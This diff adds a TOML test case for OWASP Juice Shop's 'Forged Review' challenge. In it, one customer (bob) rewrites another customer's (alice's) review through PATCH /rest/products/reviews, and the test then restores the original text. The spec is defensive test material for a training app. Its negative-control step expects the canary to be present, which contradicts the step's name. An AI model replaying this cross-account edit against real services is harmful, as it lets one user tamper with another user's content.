@@ -1,0 +1,105 @@
+# Juice Shop "Forged Review" (forgedReviewChallenge): PATCH /rest/products/reviews edits any review by its id,
+# whoever wrote it. The owner's review was written by juiceshop.sh on a product with no other reviews;
+# cleanup puts its text back.
+format = "vf.test/1"
+
+[test]
+id = "juiceshop.j3.forged-review"
+kind = "test"
+title = "A customer rewrites another customer's product review"
+oracle_class = "state_cross_principal"
+vuln_type = "bola"
+claim = "{attacker} rewrites {owner}'s product review through PATCH /rest/products/reviews, and it still shows {owner} as the author"
+attacker = { kind = "other_tenant", principal = "{attacker}" }
+victim = "{owner}"
+asset = { resource = "review", owner = "{owner}" }
+claimed = "write:review@{owner}"
+
+[params]
+owner = { type = "principal", value = "alice" }
+attacker = { type = "principal", value = "bob" }
+product = { type = "string", value = "4" }
+api = { type = "door", value = "api" }
+
+[canaries]
+message = { owner = "{attacker}", field = "review.message" }
+negative = { owner = "{attacker}", field = "review.message.negative" }
+
+[[step]]
+id = "owner-review"
+role = "setup"
+as = "{owner}"
+door = "{api}"
+method = "GET"
+path = "/rest/products/{product}/reviews"
+capture = { review_id = "$.data[0]._id", original = "$.data[0].message" }
+require = { status = [200] }
+
+[[step]]
+id = "baseline"
+role = "baseline"
+as = "{owner}"
+door = "{api}"
+method = "GET"
+path = "/rest/products/{product}/reviews"
+expect = { oracle = "record_present", fields = { _id = "{review_id}", author = "{owner.email}", message = "{original}" } }
+
+[[step]]
+id = "anonymous-edits"
+role = "negative_attack"
+as = "anonymous"
+door = "{api}"
+method = "PATCH"
+path = "/rest/products/reviews"
+json = { id = "{review_id}", message = "{canary:negative}" }
+write = true
+
+[[step]]
+id = "anonymous-edit-didnt-take"
+role = "negative_control"
+as = "{owner}"
+door = "{api}"
+method = "GET"
+path = "/rest/products/{product}/reviews"
+expect = { oracle = "canary_present", canary = "negative" }
+
+[[step]]
+id = "other-customer-edits"
+role = "attack"
+as = "{attacker}"
+door = "{api}"
+method = "PATCH"
+path = "/rest/products/reviews"
+json = { id = "{review_id}", message = "{canary:message}" }
+write = true
+
+[[step]]
+id = "owners-review-says-it"
+role = "crossing"
+as = "{owner}"
+door = "{api}"
+method = "GET"
+path = "/rest/products/{product}/reviews"
+expect = { oracle = "record_present", fields = { _id = "{review_id}", author = "{owner.email}", message = "{canary:message}" } }
+
+[[step]]
+id = "restore"
+role = "cleanup"
+as = "{owner}"
+door = "{api}"
+method = "PATCH"
+path = "/rest/products/reviews"
+json = { id = "{review_id}", message = "{original}" }
+write = true
+require = { status = [200] }
+
+[impact]
+level = "observed"
+confidentiality = "none"
+integrity = "low"
+availability = "none"
+subsequent = { confidentiality = "none", integrity = "none", availability = "none" }
+
+[replay]
+clean_sessions = 2
+attempts = 1
